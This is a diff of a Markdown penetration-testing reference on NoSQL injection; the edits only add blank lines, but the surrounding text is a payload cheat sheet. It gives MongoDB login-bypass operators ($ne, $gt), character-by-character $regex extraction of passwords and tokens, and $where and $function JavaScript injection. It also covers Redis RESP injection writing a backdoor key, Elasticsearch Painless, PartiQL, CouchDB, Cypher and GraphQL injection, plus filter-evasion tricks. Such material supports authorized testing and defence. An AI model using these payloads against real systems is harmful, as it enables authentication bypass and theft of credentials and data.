@@ -52,6 +52,7 @@ MongoDB (primary), Redis, Elasticsearch, DynamoDB, Cassandra, CouchDB, Neo4j. Co
 ### Operator Probe
 
 Test whether operators pass through to the database:
+
 ```json
 {"username": {"$gt": ""}, "password": {"$gt": ""}}
 ```
@@ -65,17 +66,21 @@ If authentication succeeds or response differs, operator injection is confirmed.
 The classic operator injection against login queries of the form `db.users.findOne({username: input.username, password: input.password})`:
 
 **JSON body injection:**
+
 ```json
 {"username": {"$ne": null}, "password": {"$ne": null}}
 ```
+
 Matches the first document where both fields are non-null — typically the first user/admin.
 
 **Form body (bracket notation):**
+
 ```
 username[$ne]=invalid&password[$ne]=invalid
 ```
 
 **Variations:**
+
 ```json
 {"username": "admin", "password": {"$gt": ""}}
 {"username": {"$regex": ".*"}, "password": {"$gt": ""}}
@@ -85,28 +90,34 @@ username[$ne]=invalid&password[$ne]=invalid
 ### Blind Data Extraction via `$regex`
 
 When the query result is not directly reflected but observable (boolean response, redirect, timing), extract field values character by character using `$regex`:
+
 ```json
 {"username": "admin", "password": {"$regex": "^a"}}
 {"username": "admin", "password": {"$regex": "^b"}}
 ...
 ```
+
 Binary search the character space to minimize requests. Works on any string field (token, reset code, API key).
 
 ### `$where` JavaScript Injection
 
 If `$where` operator is enabled (disabled by default in MongoDB 7.0+; MongoDB 4.4–6.x deprecated it but left `javascriptEnabled` defaulting to `true`), inject arbitrary server-side JavaScript:
+
 ```json
 {"$where": "function(){return this.role == 'admin'}"}                          // direct filter — returns matching documents
 {"$where": "function(){return this.username == 'admin' && sleep(2000)}"}       // timing oracle only — sleep() returns undefined (falsy), so no documents are returned; observe latency
 ```
+
 `sleep()` is available in older MongoDB for blind extraction via response-time differential.
 
 ### `$function` and `$accumulator` (MongoDB 4.4+)
 
 Server-side JavaScript in aggregations. `$function` must live inside an expression context — `$expr`, `$project`, `$addFields`, etc. — not as a top-level filter:
+
 ```json
 {"$expr": {"$function": {"body": "function(doc){return doc.role == 'admin'}", "args": ["$$ROOT"], "lang": "js"}}}
 ```
+
 Gated by the same `javascriptEnabled` parameter as `$where`, but reachable through aggregation endpoints — useful when `$where` is filtered at the query layer but aggregation pipelines remain user-influenceable.
 
 ### Aggregation Pipeline Injection
@@ -116,10 +127,13 @@ Gated by the same `javascriptEnabled` parameter as `$where`, but reachable throu
 ### Redis Command Injection
 
 When Redis commands are constructed by string concatenation:
+
 ```python
 redis.execute_command(f"SET {user_key} {value}")
 ```
+
 Inject newline characters (`\r\n`) to inject additional Redis commands (RESP protocol injection):
+
 ```
 key\r\nSET backdoor attacker_controlled\r\nSET dummy
 ```
@@ -127,6 +141,7 @@ key\r\nSET backdoor attacker_controlled\r\nSET dummy
 ### Elasticsearch Query String Injection
 
 `query_string` and `simple_query_string` accept Lucene syntax. User input flowing directly:
+
 ```
 q=normal+search            →   normal results
 q=*                        →   all documents
@@ -135,14 +150,17 @@ q=_exists_:password_hash   →   existence probe
 ```
 
 For Painless script injection via `_update`:
+
 ```json
 {"script": {"source": "ctx._source.role = params.r", "params": {"r": "admin"}}}
 ```
+
 If the `source` field is user-controlled, inject arbitrary Painless.
 
 ### DynamoDB FilterExpression Injection
 
 PartiQL injection allows expansion of intended queries:
+
 ```sql
 -- Intended:
 SELECT * FROM Users WHERE username = 'input'
@@ -165,12 +183,14 @@ No `SLEEP` or OOB primitive natively — detection is boolean/error-based only.
 ### CouchDB Mango and View Injection
 
 Mango selectors on `_find` accept operator payloads in the same shape as MongoDB:
+
 ```json
 POST /db/_find  { "selector": {"username": "admin", "password": {"$gt": ""}} }
 POST /db/_find  { "selector": {"role": {"$regex": "^admin"}} }
 ```
 
 `_design` document injection — if user input flows into a design doc's `views.<name>.map`, the JavaScript runs server-side in the Couch sandbox on every view query:
+
 ```json
 {"views": {"x": {"map": "function(doc){ emit(doc._id, doc) }"}}}
 ```
@@ -180,6 +200,7 @@ Also probe `_all_docs?include_docs=true` for unscoped enumeration and check for 
 ### Neo4j Cypher Injection
 
 When user input is concatenated into Cypher rather than passed as a parameter (`$param`):
+
 ```python
 # Vulnerable
 session.run(f"MATCH (u:User {{name: '{name}'}}) RETURN u")
@@ -196,20 +217,25 @@ session.run(f"MATCH (u:User {{name: '{name}'}}) RETURN u")
 ### GraphQL Variable Injection
 
 Resolvers passing variables straight into a backing NoSQL filter are a common chained vector:
+
 ```graphql
 query Login($input: UserFilter!) {
   user(filter: $input) { id role }
 }
 ```
+
 With `$input` reaching `db.users.findOne(input)`, send:
+
 ```json
 {"input": {"username": "admin", "password": {"$ne": ""}}}
 ```
+
 Use introspection (`__schema`, `__type`) to enumerate which input types accept arbitrary objects — those are the operator-injection candidates.
 
 ### Server-Side JavaScript Detection and DoS
 
 Fingerprint SSJS state before investing in `$where` / `$function` payloads:
+
 ```javascript
 db.adminCommand({getParameter: 1, javascriptEnabled: 1})
 ```
@@ -240,6 +266,7 @@ DoS surface (use only with explicit authorization scope):
 - `$expr` with `$ne` for complex comparisons: `{"$expr": {"$ne": ["$password", "wrong"]}}`
 
 **Structure Manipulation**
+
 - Dotted-key vs nested object: `{"a.b": "c"}` vs `{"a": {"b": "c"}}` — sanitizers often strip one form but pass the other
 - Array vs object operator wrapping: some parsers treat `["$or", ...]` as operator arrays
 - Prototype pollution: `__proto__` and `constructor.prototype` keys in JSON bodies polluting Object prototypes consumed downstream by query builders
